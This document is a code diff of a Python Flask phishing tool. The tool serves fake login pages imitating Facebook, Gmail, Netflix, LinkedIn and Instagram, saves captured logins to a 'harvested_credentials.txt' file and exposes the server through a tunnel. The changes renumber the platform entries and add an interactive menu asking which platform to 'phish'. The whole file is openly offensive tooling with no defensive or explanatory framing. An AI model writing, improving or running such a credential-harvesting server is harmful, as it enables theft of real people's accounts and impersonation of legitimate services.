@@ -12,7 +12,7 @@ CREDENTIALS_FILE = "harvested_credentials.txt"
 
 # Social Media Platforms Configuration
 PLATFORMS = {
-    "facebook": {
+    "1": {
         "name": "Facebook",
         "url": "https://www.facebook.com/login/",
         "template": """
@@ -27,7 +27,7 @@ PLATFORMS = {
         </html>
         """
     },
-    "gmail": {
+    "2": {
         "name": "Gmail",
         "url": "https://accounts.google.com/signin/v2/identifier?service=mail&passive=true&rm=false&continue=https%3A%2F%2Fmail.google.com%2Fmail%2F&ss=1&scc=1&ltmpl=default&ltmplcache=2&emr=1#identifier",
         "template": """
@@ -42,7 +42,7 @@ PLATFORMS = {
         </html>
         """
     },
-    "netflix": {
+    "3": {
         "name": "Netflix",
         "url": "https://www.netflix.com/login",
         "template": """
@@ -57,7 +57,7 @@ PLATFORMS = {
         </html>
         """
     },
-    "linkedin": {
+    "4": {
         "name": "LinkedIn",
         "url": "https://www.linkedin.com/uas/login",
         "template": """
@@ -72,7 +72,7 @@ PLATFORMS = {
         </html>
         """
     },
-    "instagram": {
+    "5": {
         "name": "Instagram",
         "url": "https://www.instagram.com/accounts/login/",
         "template": """
@@ -96,8 +96,8 @@ app = Flask(__name__)
 @app.route("/")
 def index():
     platform_options = "\n".join(
-        f"{PLATFORMS[platform]['name']}"
-        for platform in PLATFORMS
+        f"{i}: {PLATFORMS[i]['name']}"
+        for i in PLATFORMS
     )
     return f"""
     <html>
@@ -182,7 +182,21 @@ def main():
     tunnel_url = setup_tunnel()
 
     if tunnel_url:
-        # Start Flask app
+        # Print the platforms
+        print("Select a platform to phish:")
+        for i in PLATFORMS:
+            print(f"{i}: {PLATFORMS[i]['name']}")
+
+        # Ask the user to select a platform
+        while True:
+            platform = input("Enter the number of the platform you want to phish: ")
+
+            # Check if the platform is valid
+            if platform in PLATFORMS:
+                break
+            print("Invalid platform. Please try again.")
+
+        # Start the phishing server
         app.run(host="0.0.0.0", port=5000, debug=False)
 
 # Start the phishing server
@@ -191,9 +205,4 @@ if __name__ == "__main__":
     if not os.path.exists(CREDENTIALS_FILE):
         open(CREDENTIALS_FILE, "w").close()
 
-    print("Phishing server online. Select a platform to start phishing:")
-    for platform in PLATFORMS:
-        print(f"- {PLATFORMS[platform]['name']}")
-
-    # Start the Flask app
     main()
